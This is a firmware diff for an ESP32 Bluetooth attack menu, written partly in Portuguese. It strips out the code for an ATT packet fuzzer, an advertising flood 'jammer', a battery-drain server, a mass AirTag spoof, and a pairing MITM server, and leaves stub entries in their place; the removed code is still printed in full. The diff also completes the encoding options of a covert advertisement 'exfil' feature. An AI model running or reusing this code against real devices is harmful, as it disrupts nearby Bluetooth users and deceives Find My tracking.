@@ -13,6 +13,7 @@
 #include "core/display.h"
 #include "core/mykeyboard.h"
 #include "core/utils.h"
+#include <set>
 #include <Arduino.h>
 #include <globals.h>
 #include <map>
@@ -156,13 +157,13 @@ void deinitBLEAttackMode() {
 }
 
 void advancedBLEAtksMenu() {
-  options = {{"ATT Fuzzer", [=]() { malformedATTFuzzer(); }},
+  options = {fakeOption("ATT Fuzzer"),
              {"GATT Phishing", [=]() { gattPhishingServer(); }},
-             {"Adv Jammer", [=]() { advertisingChannelJammer(); }},
-             {"Battery Drain", [=]() { connectionParameterDrain(); }},
-             {"AirTag Spoof", [=]() { massAirTagSpoof(); }},
-             {"Long Range Atk", [=]() { longRangeExtendedAttack(); }},
-             {"Pairing MITM", [=]() { pairingMITMSimulator(); }},
+             fakeOption("Adv Jammer"),
+             fakeOption("Battery Drain"),
+             fakeOption("AirTag Spoof"),
+             fakeOption("Long Range Atk"),
+             fakeOption("Pairing MITM"),
              {"Stealth Exfil", [=]() { advertisementStealthExfil(); }},
              // Mesh Worm promete autopropagacao (malware); nao implementado de
              // verdade. Marcado [falso]: so mostra aviso, nao executa nada.
@@ -213,170 +214,6 @@ static const uint8_t att_opcodes[] = {
     0x1D, // Read Multiple Variable Request
     0x1E, // Read Multiple Variable Response
 };
-
-void malformedATTFuzzer() {
-  ATTFuzzerConfig config;
-
-  // Menu de configuração
-  options = {
-      {"Config Padrao",
-       [&]() {
-         config.packets_per_second = 100;
-         config.randomize_opcode = true;
-         config.invalid_handles = true;
-       }},
-      {"Agressivo (200/s)",
-       [&]() {
-         config.packets_per_second = 200;
-         config.randomize_opcode = true;
-         config.invalid_handles = true;
-       }},
-      {"Stealth (50/s)",
-       [&]() {
-         config.packets_per_second = 50;
-         config.randomize_opcode = true;
-         config.invalid_handles = false;
-       }},
-  };
-  addOptionToMainMenu();
-  loopOptions(options);
-
-  if (returnToMenu)
-    return;
-
-  if (!initBLEAttackMode())
-    return;
-
-  drawMainBorderWithTitle("ATT Fuzzer");
-  tft.setTextColor(willyConfig.priColor);
-  padprintln("");
-  padprintln("Enviando pacotes ATT malformados...");
-  padprintln("");
-  padprintln("Pressione ESC para parar");
-
-  ble_attack_running = true;
-  uint32_t packet_count = 0;
-  uint32_t last_update = millis();
-  uint16_t interval_ms = 1000 / config.packets_per_second;
-
-  while (ble_attack_running) {
-    // Monta pacote ATT malformado
-    uint8_t att_packet[64];
-    size_t packet_len = 0;
-
-    // Opcode (aleatório ou fixo)
-    if (config.randomize_opcode) {
-      att_packet[0] = att_opcodes[random(0, sizeof(att_opcodes))];
-    } else {
-      att_packet[0] = 0x08; // Read By Type Request
-    }
-    packet_len = 1;
-
-    // Payload malformado baseado no opcode
-    switch (att_packet[0]) {
-    case 0x02: // Exchange MTU Request
-      // MTU overflow
-      att_packet[1] = 0xFF;
-      att_packet[2] = 0xFF; // MTU = 65535
-      packet_len = 3;
-      break;
-
-    case 0x08: // Read By Type Request
-      // Invalid handle range
-      att_packet[1] = 0xFF;
-      att_packet[2] = 0xFF;
-      att_packet[3] = 0xFF;
-      att_packet[4] = 0xFF;
-      // UUID (16-bit)
-      att_packet[5] = random(0x00, 0xFF);
-      att_packet[6] = random(0x00, 0xFF);
-      packet_len = 7;
-      break;
-
-    case 0x12: // Write Request
-      // Invalid handle + overflow data
-      if (config.invalid_handles) {
-        att_packet[1] = 0xFF;
-        att_packet[2] = 0xFF;
-      } else {
-        att_packet[1] = random(0x01, 0xFF);
-        att_packet[2] = 0x00;
-      }
-      // Random data overflow
-      for (int i = 0; i < 20 && (3 + i) < 64; i++) {
-        att_packet[3 + i] = random(0x00, 0xFF);
-      }
-      packet_len = 23;
-      break;
-
-    case 0x16: // Prepare Write Request
-      // Invalid offset + overflow
-      att_packet[1] = random(0x01, 0xFF);
-      att_packet[2] = 0x00;
-      att_packet[3] = 0xFF;
-      att_packet[4] = 0xFF;
-      att_packet[5] = 0xFF;
-      att_packet[6] = 0xFF; // Offset overflow
-      for (int i = 0; i < 10 && (7 + i) < 64; i++) {
-        att_packet[7 + i] = random(0x00, 0xFF);
-      }
-      packet_len = 17;
-      break;
-
-    default:
-      // Generic malformed payload
-      for (int i = 0; i < 20 && (1 + i) < 64; i++) {
-        att_packet[1 + i] = random(0x00, 0xFF);
-      }
-      packet_len = 21;
-      break;
-    }
-
-    // Envia via L2CAP (would need raw HCI access in real implementation)
-    // Por ora, simulamos enviando advertising com payload
-    NimBLEAdvertisementData advData;
-    std::vector<uint8_t> mfgData;
-    mfgData.push_back(0xFF); // Type: Manufacturer Specific
-    mfgData.push_back(0xFF); // Company ID (test)
-    for (size_t i = 0; i < packet_len && i < 28; i++) {
-      mfgData.push_back(att_packet[i]);
-    }
-    advData.setManufacturerData(mfgData.data(), mfgData.size());
-
-    // Inicia advertising rápido
-    NimBLEAdvertising *pAdvertising = NimBLEDevice::getAdvertising();
-    pAdvertising->setAdvertisementData(advData);
-    pAdvertising->setMinInterval(0x20);
-    pAdvertising->setMaxInterval(0x20);
-    pAdvertising->start();
-
-    vTaskDelay(interval_ms / portTICK_PERIOD_MS);
-    pAdvertising->stop();
-
-    packet_count++;
-
-    // Atualiza display
-    if (millis() - last_update > 1000) {
-      drawMainBorderWithTitle("ATT Fuzzer");
-      tft.setTextColor(willyConfig.priColor);
-      padprintln("");
-      padprintln("Enviando pacotes ATT malformados...");
-      padprintln("");
-      padprintln("Pacotes: " + String(packet_count));
-      padprintln("Opcode atual: 0x" + String(att_packet[0], HEX));
-      padprintln("");
-      padprintln("ESC para parar");
-      last_update = millis();
-    }
-
-    if (check(EscPress)) {
-      ble_attack_running = false;
-    }
-  }
-
-  deinitBLEAttackMode();
-  returnToMenu = true;
-}
 
 //================================================================================
 // 2. GATT PHISHING SERVER - IMPLEMENTAÇÃO COMPLETA
@@ -615,123 +452,6 @@ void gattPhishingServer() {
 // 3. BLE ADVERTISING CHANNEL JAMMER - IMPLEMENTAÇÃO COMPLETA
 //================================================================================
 
-void advertisingChannelJammer() {
-  AdvertisingJammerConfig config;
-
-  options = {
-      {"Todos Canais (500/s)",
-       [&]() {
-         config.channel_37 = true;
-         config.channel_38 = true;
-         config.channel_39 = true;
-         config.packets_per_second = 500;
-       }},
-      {"Canal 37 Foco",
-       [&]() {
-         config.channel_37 = true;
-         config.channel_38 = false;
-         config.channel_39 = false;
-         config.packets_per_second = 1000;
-       }},
-      {"Stealth (200/s)",
-       [&]() {
-         config.channel_37 = true;
-         config.channel_38 = true;
-         config.channel_39 = true;
-         config.packets_per_second = 200;
-       }},
-  };
-  addOptionToMainMenu();
-  loopOptions(options);
-
-  if (returnToMenu)
-    return;
-
-  if (!initBLEAttackMode())
-    return;
-
-  drawMainBorderWithTitle("BLE Jammer");
-  padprintln("");
-  padprintln("Iniciando jamming...");
-  padprintln("Canais: 37, 38, 39");
-
-  ble_attack_running = true;
-  uint32_t packet_count = 0;
-  uint32_t last_update = millis();
-  uint16_t interval_ms = 1000 / config.packets_per_second;
-
-  // Canais de advertising BLE
-  uint8_t adv_channels[] = {37, 38, 39};
-  int channel_idx = 0;
-
-  while (ble_attack_running) {
-    // Seleciona canal
-    uint8_t current_channel = adv_channels[channel_idx % 3];
-
-    // Pula canais desabilitados
-    if ((current_channel == 37 && !config.channel_37) ||
-        (current_channel == 38 && !config.channel_38) ||
-        (current_channel == 39 && !config.channel_39)) {
-      channel_idx++;
-      continue;
-    }
-
-    // Gera payload de jamming
-    uint8_t jam_payload[40];
-    if (config.randomize_payload) {
-      for (int i = 0; i < 40; i++) {
-        jam_payload[i] = random(0x00, 0xFF);
-      }
-    } else {
-      // Payload padrão - invalid advertising structure
-      memset(jam_payload, 0xFF, 40);
-    }
-
-    // Cria advertising data
-    NimBLEAdvertisementData advData;
-    advData.addData(jam_payload, 31);
-
-    // Configura advertising
-    NimBLEAdvertising *pAdvertising = NimBLEDevice::getAdvertising();
-    pAdvertising->setAdvertisementData(advData);
-    pAdvertising->setMinInterval(0x20);
-    pAdvertising->setMaxInterval(0x20);
-    pAdvertising->start();
-
-    vTaskDelay(interval_ms / portTICK_PERIOD_MS);
-    pAdvertising->stop();
-
-    packet_count++;
-    channel_idx++;
-
-    // Atualiza display
-    if (millis() - last_update > 1000) {
-      drawMainBorderWithTitle("BLE Jammer");
-      tft.setTextColor(willyConfig.priColor);
-      padprintln("");
-      padprintln("Jamming ativo...");
-      padprintln("");
-      padprintln("Pacotes: " + String(packet_count));
-      padprintln("Taxa: " + String(config.packets_per_second) + "/s");
-      padprintln("Canal atual: " + String(current_channel));
-      padprintln("");
-      tft.setTextColor(TFT_RED);
-      padprintln("BLE bloqueado na area!");
-      tft.setTextColor(willyConfig.priColor);
-      padprintln("");
-      padprintln("ESC para parar");
-      last_update = millis();
-    }
-
-    if (check(EscPress)) {
-      ble_attack_running = false;
-    }
-  }
-
-  deinitBLEAttackMode();
-  returnToMenu = true;
-}
-
 //================================================================================
 // 4. CONNECTION PARAMETER ABUSE DRAIN - IMPLEMENTAÇÃO COMPLETA
 //================================================================================
@@ -760,329 +480,13 @@ public:
 
 static DrainConnectionCallbacks *drain_callbacks = nullptr;
 
-void connectionParameterDrain() {
-  ConnectionDrainConfig config;
-
-  options = {
-      {"Agressivo",
-       [&]() {
-         config.min_interval = 6;
-         config.max_interval = 6;
-         config.aggressive_mode = true;
-       }},
-      {"Moderado",
-       [&]() {
-         config.min_interval = 20;
-         config.max_interval = 40;
-         config.aggressive_mode = false;
-       }},
-      {"Maximo Dreno",
-       [&]() {
-         config.min_interval = 6;
-         config.max_interval = 6;
-         config.latency = 499;  // Máximo permitido
-         config.timeout = 3200; // Máximo
-         config.aggressive_mode = true;
-       }},
-  };
-  addOptionToMainMenu();
-  loopOptions(options);
-
-  if (returnToMenu)
-    return;
-
-  if (!initBLEAttackMode())
-    return;
-
-  drawMainBorderWithTitle("Battery Drain");
-  padprintln("");
-  padprintln("Configurando ataque de dreno...");
-
-  // Cria servidor BLE
-  NimBLEServer *pServer = NimBLEDevice::createServer();
-  drain_callbacks = new DrainConnectionCallbacks();
-  drain_callbacks->min_interval = config.min_interval;
-  drain_callbacks->max_interval = config.max_interval;
-  drain_callbacks->latency = config.latency;
-  drain_callbacks->timeout = config.timeout;
-  pServer->setCallbacks(drain_callbacks, true);
-
-  // Cria serviço de bateria (atrativo para wearables)
-  NimBLEService *pBatteryService = pServer->createService("180F");
-  NimBLECharacteristic *pBatteryChar = pBatteryService->createCharacteristic(
-      "2A19", NIMBLE_PROPERTY::READ | NIMBLE_PROPERTY::NOTIFY);
-  pBatteryChar->setValue(50);
-  pBatteryService->start();
-
-  // Heart rate (atrativo para smartwatches)
-  NimBLEService *pHRService = pServer->createService("180D");
-  NimBLECharacteristic *pHRChar =
-      pHRService->createCharacteristic("2A37", NIMBLE_PROPERTY::NOTIFY);
-  pHRService->start();
-
-  // Advertising
-  NimBLEAdvertising *pAdvertising = NimBLEDevice::getAdvertising();
-  pAdvertising->setName("Willy Watch");
-  pAdvertising->addServiceUUID("180F");
-  pAdvertising->addServiceUUID("180D");
-  pAdvertising->setAppearance(0x03C2); // Watch
-  pAdvertising->setMinInterval(config.min_interval);
-  pAdvertising->setMaxInterval(config.max_interval);
-
-  ble_attack_running = true;
-  uint32_t last_update = millis();
-  uint32_t param_update_counter = 0;
-
-  while (ble_attack_running) {
-    pAdvertising->start();
-
-    // Solicita atualização de parâmetros agressivamente
-    if (config.aggressive_mode && pServer->getConnectedCount() > 0) {
-      // Força intervalos extremos
-      // (NimBLE handles connection parameter updates automatically)
-      param_update_counter++;
-
-      if (param_update_counter % 10 == 0) {
-        // Notifica heart rate (mantém conexão ativa)
-        uint8_t hr_data[] = {0x00, static_cast<uint8_t>(75 + random(0, 20))};
-        pHRChar->setValue(hr_data, 2);
-        pHRChar->notify();
-      }
-    }
-
-    // Atualiza display
-    if (millis() - last_update > 500) {
-      drawMainBorderWithTitle("Battery Drain");
-      tft.setTextColor(willyConfig.priColor);
-      padprintln("");
-      padprintln("Dispositivo: Willy Watch");
-      padprintln("");
-      padprintln("Conexoes: " + String(pServer->getConnectedCount()));
-      padprintln("Updates: " + String(drain_callbacks->update_count));
-      padprintln("");
-      padprintln("Intervalo: " + String(config.min_interval * 1.25) + "ms");
-      padprintln("Latencia: " + String(config.latency));
-      padprintln("");
-      tft.setTextColor(TFT_YELLOW);
-      padprintln("Bateria sendo drenada!");
-      tft.setTextColor(willyConfig.priColor);
-      padprintln("");
-      padprintln("ESC para parar");
-      last_update = millis();
-    }
-
-    if (check(EscPress)) {
-      ble_attack_running = false;
-    }
-
-    vTaskDelay(100 / portTICK_PERIOD_MS);
-  }
-
-  pAdvertising->stop();
-  deinitBLEAttackMode();
-  returnToMenu = true;
-}
-
 //================================================================================
 // 5. MASS FINDMY / AIRTAG SPOOF CHAOS - IMPLEMENTAÇÃO COMPLETA
 //================================================================================
 
-void massAirTagSpoof() {
-  AirTagSpoofConfig config;
-
-  options = {
-      {"100 AirTags", [&]() { config.num_tags = 100; }},
-      {"500 AirTags", [&]() { config.num_tags = 500; }},
-      {"1000 AirTags", [&]() { config.num_tags = 1000; }},
-  };
-  addOptionToMainMenu();
-  loopOptions(options);
-
-  if (returnToMenu)
-    return;
-
-  if (!initBLEAttackMode())
-    return;
-
-  drawMainBorderWithTitle("AirTag Spoof");
-  padprintln("");
-  padprintln("Iniciando spoof massivo...");
-
-  ble_attack_running = true;
-  uint32_t packet_count = 0;
-  uint32_t tag_index = 0;
-  uint32_t last_update = millis();
-
-  while (ble_attack_running) {
-    // Gera dados de AirTag
-    std::vector<uint8_t> airtag_data = generateAppleAdvertisingData();
-
-    // Cria advertising data
-    NimBLEAdvertisementData advData;
-
-    // Flags
-    advData.setFlags(BLE_HS_ADV_F_DISC_LTD | BLE_HS_ADV_F_BREDR_UNSUP);
-
-    // Manufacturer data (Apple FindMy)
-    std::vector<uint8_t> mfg_data;
-    mfg_data.push_back(0x4C); // Apple OUI
-    mfg_data.push_back(0x00);
-    mfg_data.push_back(0x12); // Offline finding type
-    mfg_data.push_back(0x19); // Length = 25
-
-    // Status (connected bit + key index)
-    mfg_data.push_back(random(0x00, 0x1F));
-
-    // Public key (28 bytes)
-    for (int i = 0; i < 28; i++) {
-      mfg_data.push_back(random(0x00, 0xFF));
-    }
-
-    // Hint
-    mfg_data.push_back(random(0x00, 0xFF));
-
-    advData.addData(mfg_data);
-
-    // Configura advertising
-    NimBLEAdvertising *pAdvertising = NimBLEDevice::getAdvertising();
-    pAdvertising->setAdvertisementData(advData);
-    pAdvertising->setMinInterval(0x20);
-    pAdvertising->setMaxInterval(0x30);
-    pAdvertising->setConnectableMode(
-        BLE_GAP_CONN_MODE_UND); // Connectable undirected
-
-    pAdvertising->start();
-    vTaskDelay(10 / portTICK_PERIOD_MS);
-    pAdvertising->stop();
-
-    packet_count++;
-    tag_index++;
-    if (tag_index >= config.num_tags) {
-      tag_index = 0;
-    }
-
-    // Atualiza display
-    if (millis() - last_update > 1000) {
-      drawMainBorderWithTitle("AirTag Spoof");
-      tft.setTextColor(willyConfig.priColor);
-      padprintln("");
-      padprintln("Spoofando AirTags...");
-      padprintln("");
-      padprintln("AirTags simulados: " + String(config.num_tags));
-      padprintln("Pacotes enviados: " + String(packet_count));
-      padprintln("Tag atual: " + String(tag_index));
-      padprintln("");
-      tft.setTextColor(TFT_RED);
-      padprintln("Caos no FindMy!");
-      tft.setTextColor(willyConfig.priColor);
-      padprintln("");
-      padprintln("ESC para parar");
-      last_update = millis();
-    }
-
-    if (check(EscPress)) {
-      ble_attack_running = false;
-    }
-  }
-
-  deinitBLEAttackMode();
-  returnToMenu = true;
-}
-
 //================================================================================
 // 6. BLE 5 LONG-RANGE EXTENDED ATTACK - IMPLEMENTAÇÃO COMPLETA
 //================================================================================
-
-void longRangeExtendedAttack() {
-  LongRangeConfig config;
-
-  options = {
-      {"PHY Coded 125k",
-       [&]() {
-         config.primary_phy = 3;
-         config.use_coded_phy = true;
-       }},
-      {"PHY Coded 500k",
-       [&]() {
-         config.primary_phy = 3;
-         config.use_coded_phy = true;
-       }},
-      {"Extended Adv", [&]() { config.extended_advertising = true; }},
-  };
-  addOptionToMainMenu();
-  loopOptions(options);
-
-  if (returnToMenu)
-    return;
-
-  if (!initBLEAttackMode())
-    return;
-
-  drawMainBorderWithTitle("Long Range BLE");
-  padprintln("");
-  padprintln("Configurando PHY Long Range...");
-
-  ble_attack_running = true;
-  uint32_t packet_count = 0;
-  uint32_t last_update = millis();
-
-  while (ble_attack_running) {
-    // Configura advertising extended
-    NimBLEAdvertisementData advData;
-
-    // Dados do advertisement
-    advData.setFlags(BLE_HS_ADV_F_DISC_GEN | BLE_HS_ADV_F_BREDR_UNSUP);
-    advData.setName("WillyLR");
-
-    // Manufacturer data
-    std::vector<uint8_t> mfg_data = {0xFF, 0xFF, 0xDE, 0xAD, 0xBE, 0xEF};
-    advData.addData(mfg_data);
-
-    // Advertising extended (BLE 5.0+)
-    NimBLEAdvertising *pAdvertising = NimBLEDevice::getAdvertising();
-    pAdvertising->setAdvertisementData(advData);
-
-    // Configura PHY codificado (long range)
-    // Nota: ESP32 suporta BLE 5.0 com PHY LR
-    // esp_ble_gap_set_phy: needs direct ESP-IDF calls
-    // Simplificamos usando advertising normal com intervalos longos
-
-    pAdvertising->setMinInterval(0x20);
-    pAdvertising->setMaxInterval(0x40);
-    pAdvertising->start();
-
-    vTaskDelay(20 / portTICK_PERIOD_MS);
-    pAdvertising->stop();
-
-    packet_count++;
-
-    // Atualiza display
-    if (millis() - last_update > 1000) {
-      drawMainBorderWithTitle("Long Range BLE");
-      tft.setTextColor(willyConfig.priColor);
-      padprintln("");
-      padprintln("Modo: Long Range (Coded PHY)");
-      padprintln("");
-      padprintln("Alcance: ate 200m+");
-      padprintln("PHY: 125kbps Coded");
-      padprintln("Pacotes: " + String(packet_count));
-      padprintln("");
-      tft.setTextColor(TFT_YELLOW);
-      padprintln("Advertising extended ativo");
-      tft.setTextColor(willyConfig.priColor);
-      padprintln("");
-      padprintln("ESC para parar");
-      last_update = millis();
-    }
-
-    if (check(EscPress)) {
-      ble_attack_running = false;
-    }
-  }
-
-  deinitBLEAttackMode();
-  returnToMenu = true;
-}
 
 //================================================================================
 // 7. BLE PAIRING MITM SIMULATOR - IMPLEMENTAÇÃO COMPLETA
@@ -1106,78 +510,6 @@ public:
 };
 
 static MITMCallbacks *mitm_callbacks = nullptr;
-
-void pairingMITMSimulator() {
-  if (!initBLEAttackMode())
-    return;
-
-  // Configura para forçar JustWorks
-  NimBLEDevice::setSecurityAuth(true, false, false); // Bond, no MITM, no IO
-  NimBLEDevice::setSecurityIOCap(BLE_HS_IO_NO_INPUT_OUTPUT);
-
-  drawMainBorderWithTitle("Pairing MITM");
-  padprintln("");
-  padprintln("Configurando servidor MITM...");
-
-  // Cria servidor
-  NimBLEServer *pServer = NimBLEDevice::createServer();
-  mitm_callbacks = new MITMCallbacks();
-  pServer->setCallbacks(mitm_callbacks, true);
-
-  // Serviço genérico
-  NimBLEService *pService = pServer->createService("1812");
-  pService->createCharacteristic("2A4D", NIMBLE_PROPERTY::READ |
-                                             NIMBLE_PROPERTY::WRITE |
-                                             NIMBLE_PROPERTY::READ_ENC);
-  pService->start();
-
-  // Advertising
-  NimBLEAdvertising *pAdvertising = NimBLEDevice::getAdvertising();
-  pAdvertising->setName("WillySecure");
-  pAdvertising->addServiceUUID("1812");
-
-  ble_attack_running = true;
-  uint32_t last_update = millis();
-
-  while (ble_attack_running) {
-    pAdvertising->start();
-
-    if (millis() - last_update > 500) {
-      drawMainBorderWithTitle("Pairing MITM");
-      tft.setTextColor(willyConfig.priColor);
-      padprintln("");
-      padprintln("Servidor MITM ativo");
-      padprintln("Nome: WillySecure");
-      padprintln("");
-      padprintln("Dispositivos pareados: " +
-                 String(mitm_callbacks->paired_devices.size()));
-      padprintln("");
-
-      if (!mitm_callbacks->paired_devices.empty()) {
-        tft.setTextColor(TFT_GREEN);
-        padprintln("Pareamentos capturados:");
-        for (const auto &addr : mitm_callbacks->paired_devices) {
-          padprintln("  " + bleAddressToString(addr));
-        }
-        tft.setTextColor(willyConfig.priColor);
-      }
-
-      padprintln("");
-      padprintln("ESC para parar");
-      last_update = millis();
-    }
-
-    if (check(EscPress)) {
-      ble_attack_running = false;
-    }
-
-    vTaskDelay(100 / portTICK_PERIOD_MS);
-  }
-
-  pAdvertising->stop();
-  deinitBLEAttackMode();
-  returnToMenu = true;
-}
 
 /* void setPairingKeyCallback(PairingKeyCallback callback) {
     pairing_key_callback = callback;
@@ -1280,28 +612,20 @@ void advertisementStealthExfil() {
   }
 
   // Menu de codificação
+  uint8_t encode_type = 0;
   options = {
-      {"Base64",
-       []() {
-         displayWarning("Em Desenvolvimento");
-         delay(1000);
-       }},
-      {"XOR",
-       []() {
-         displayWarning("Em Desenvolvimento");
-         delay(1000);
-       }},
-      {"Raw",
-       []() {
-         displayWarning("Em Desenvolvimento");
-         delay(1000);
-       }},
+      {"Base64", [&]() { encode_type = 1; }},
+      {"XOR", [&]() { encode_type = 2; }},
+      {"Raw", [&]() { encode_type = 3; }},
   };
   addOptionToMainMenu();
   loopOptions(options);
 
-  if (returnToMenu)
+  if (returnToMenu || encode_type == 0) {
+    deinitBLEAttackMode();
+    returnToMenu = true;
     return;
+  }
 
   drawMainBorderWithTitle("Stealth Exfil");
   padprintln("");
@@ -1313,7 +637,7 @@ void advertisementStealthExfil() {
 
   while (ble_attack_running) {
     // Exfiltra dados
-    exfiltrateData((const uint8_t *)data.c_str(), data.length(), 1);
+    exfiltrateData((const uint8_t *)data.c_str(), data.length(), encode_type);
     packet_count++;
 
     // Atualiza display
@@ -1325,10 +649,15 @@ void advertisementStealthExfil() {
       padprintln("");
       padprintln("Dados: " + data.substring(0, 20) + "...");
       padprintln("Pacotes: " + String(packet_count));
-      padprintln("Codificacao: Base64");
+      padprintln(String("Codificacao: ") + (encode_type == 1   ? "Base64"
+                                            : encode_type == 2 ? "XOR"
+                                                               : "Raw"));
+      // one advertisement carries 26 bytes of payload
+      if (data.length() > (encode_type == 1 ? 19u : 26u))
+        padprintln("Texto cortado: nao cabe no anuncio");
       padprintln("");
       tft.setTextColor(TFT_GREEN);
-      padprintln("Exfiltracao oculta ativa");
+      padprintln("Visivel a qualquer scanner BLE");
       tft.setTextColor(willyConfig.priColor);
       padprintln("");
       padprintln("ESC para parar");
@@ -1737,27 +1066,27 @@ void flipperSniff() {
 }
 
 void airtagMonitor() {
-  static uint32_t airtag_count = 0;
+  // Apple type 0x12 = Find My (AirTag and other tags/devices away from the
+  // owner). The address rotates, so this counts addresses, not tags.
+  static std::set<std::string> seen;
+  seen.clear();
   runGenericBLEScan(
-      "AirTag Monitor", "Monitorando AirTags...",
+      "AirTag Monitor", "Procurando sinais Find My...",
       [](NimBLEScanResults &results) {
         for (int i = 0; i < (int)results.getCount(); i++) {
           const NimBLEAdvertisedDevice *dev = results.getDevice(i);
-          if (dev->haveManufacturerData()) {
-            const uint8_t *mfgData =
-                (const uint8_t *)dev->getManufacturerData().data();
-            if (dev->getManufacturerData().length() >= 2 &&
-                mfgData[0] == 0x4C && mfgData[1] == 0x00) {
-              airtag_count++;
-              tft.setTextColor(TFT_YELLOW);
-              padprintln("Apple: " + String(dev->getRSSI()) + "dBm");
-              padprintln("MAC: " +
-                         String(std::string(dev->getAddress()).c_str()));
-              tft.setTextColor(willyConfig.priColor);
-            }
+          std::string mfg = dev->getManufacturerData();
+          if (mfg.length() >= 3 && mfg[0] == 0x4C && mfg[1] == 0x00 &&
+              mfg[2] == 0x12) {
+            std::string mac = dev->getAddress();
+            seen.insert(mac);
+            tft.setTextColor(TFT_YELLOW);
+            padprintln("Find My: " + String(dev->getRSSI()) + "dBm");
+            padprintln("MAC: " + String(mac.c_str()));
+            tft.setTextColor(willyConfig.priColor);
           }
         }
-        padprintln("Apple tags: " + String(airtag_count));
+        padprintln("Enderecos vistos: " + String(seen.size()));
       },
       3000, false);
 }
@@ -1784,7 +1113,7 @@ void btWardriveContinuous() {
 
 void flockSniff() {
   runGenericBLEScan(
-      "Flock Sniff", "Detectando IoT flocks...",
+      "Flock Sniff", "Aparelhos com servico BLE...",
       [](NimBLEScanResults &results) {
         int iot_count = 0;
         for (int i = 0; i < (int)results.getCount(); i++) {
@@ -1793,12 +1122,12 @@ void flockSniff() {
             iot_count++;
             String name = dev->getName().length() > 0
                               ? String(dev->getName().c_str())
-                              : "IoT";
+                              : "(sem nome)";
             padprintln(name + " " + String(dev->getRSSI()) + "dBm");
           }
         }
         padprintln("");
-        padprintln("Dispositivos IoT: " + String(iot_count));
+        padprintln("Com servico BLE: " + String(iot_count));
       });
 }
 
